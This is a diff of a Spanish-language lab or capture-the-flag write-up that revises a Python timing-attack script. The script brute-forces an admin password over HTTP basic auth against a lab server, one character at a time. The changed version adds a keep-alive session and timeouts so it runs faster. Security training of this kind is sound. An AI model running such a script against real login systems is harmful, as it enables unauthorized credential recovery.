@@ -14,15 +14,14 @@ Resultado: `seclab{power attack}`
 
 Objetivo: Explotar diferencias de tiempo en la validación de contraseñas.
 
-> La primera versión (un solo sample por carácter, `r.elapsed.microseconds`) es rápida pero
-> ruidosa: un error temprano arruina toda la contraseña porque cada posición depende de la
-> anterior. Esta versión toma varias muestras por carácter y se queda con el **mínimo**
-> (el ruido de red solo puede sumar atraso, nunca restarlo, así que el mínimo se acerca más
-> al tiempo real del servidor), y muestra el top5 de cada posición para ver si la señal es clara.
+> **Qué lo hacía lento/colgado**: `requests.get()` sin sesión abre una conexión TCP **nueva**
+> en cada request. El server del lab es single-thread y se satura de conexiones → se cuelga en
+> `sock.connect()`. La clave es una `requests.Session()` con keep-alive: reusa **una sola**
+> conexión TCP para los miles de requests. Eso lo acelera ~10x y de paso elimina los cuelgues.
 >
-> También tiene `timeout` en la request: sin eso, si el server deja de responder a mitad de
-> una conexión, Python se queda esperando **para siempre** en el socket (nos pasó, hubo que
-> cortar con Ctrl+C). Con timeout, esa muestra puntual se descarta y sigue con las demás.
+> Además: el minimo de pocas muestras (el ruido de red solo suma atraso, nunca resta) y un
+> `timeout` para descartar cualquier request puntual que no responda sin frenar todo. La señal
+> es clarísima (el carácter correcto tarda ~5x más), así que con 5 muestras alcanza y sobra.
 
 ### Crear el script
 
@@ -32,19 +31,19 @@ import requests
 import string
 
 URL = "http://10.168.192.7:7138"
-REPEATS = 15      # muestras por caracter
-TIMEOUT = 3       # segundos; evita que una conexión colgada frene todo
+REPEATS = 5                 # muestras por caracter (la señal es ~5x, con pocas basta)
+TIMEOUT = (3, 5)            # (connect, read) segundos
+CHARS = string.ascii_lowercase + string.ascii_uppercase + string.digits
 
-def try_password(password: str):
-    return requests.get(URL, auth=("admin", password), timeout=TIMEOUT)
+session = requests.Session()  # keep-alive: reusa UNA conexion TCP para todo (10x mas rapido)
 
 def best_time(password: str):
     best = None
     for _ in range(REPEATS):
         try:
-            r = try_password(password)
+            r = session.get(URL, auth=("admin", password), timeout=TIMEOUT)
         except requests.exceptions.RequestException:
-            continue  # descartamos esta muestra puntual, seguimos con las demas
+            continue  # request puntual fallida: la descartamos y seguimos
         if r.status_code != 401:
             return None, r  # contraseña encontrada
         t = r.elapsed.total_seconds()
@@ -53,31 +52,24 @@ def best_time(password: str):
     return best, None
 
 def main():
-    possible_characters = list(string.ascii_lowercase + string.ascii_uppercase + string.digits)
     password = ""
-
-    pos = 0
-    while pos < 12:
+    while len(password) < 12:
         scores = []
-        for c in possible_characters:
+        for c in CHARS:
             t, r = best_time(password + c)
             if r is not None:
                 print(password + c)
                 return
-            if t is not None:  # si las 15 muestras fallaron (timeout), la descartamos
+            if t is not None:
                 scores.append((t, c))
 
         if not scores:
-            print(f"[{pos + 1:02d}/12] el server no respondió ninguna muestra, reintentando esta posición")
-            continue  # no avanza pos: vuelve a probar la misma posición
+            continue  # toda la posicion fallo: reintentar sin avanzar
 
         scores.sort(reverse=True)
-        best_c = scores[0][1]
-        password += best_c
-        pos += 1
-
-        top5 = ", ".join(f"{c!r}:{t*1000:.1f}ms" for t, c in scores[:5])
-        print(f"[{pos:02d}/12] password={password}  top5=[{top5}]")
+        password += scores[0][1]
+        top = ", ".join(f"{c!r}:{t*1000:.1f}ms" for t, c in scores[:3])
+        print(f"[{len(password):02d}/12] password={password}  top=[{top}]")
 
     print(password)
 
@@ -88,8 +80,9 @@ EOF
 
 ### Correrlo
 
-Tarda más que la versión de un solo sample (15 muestras x 62 caracteres x 12 posiciones), pero
-el "top5" que imprime en cada paso sirve para ver si hay señal real o si una posición quedó dudosa:
+Con keep-alive son ~5 x 62 x 12 ≈ 3700 requests sobre una sola conexión, debería tardar
+menos de un minuto. El "top" de cada paso muestra el ganador vs los siguientes para confirmar
+que la señal es clara:
 
 ```bash
 python3 /tmp/timing.py
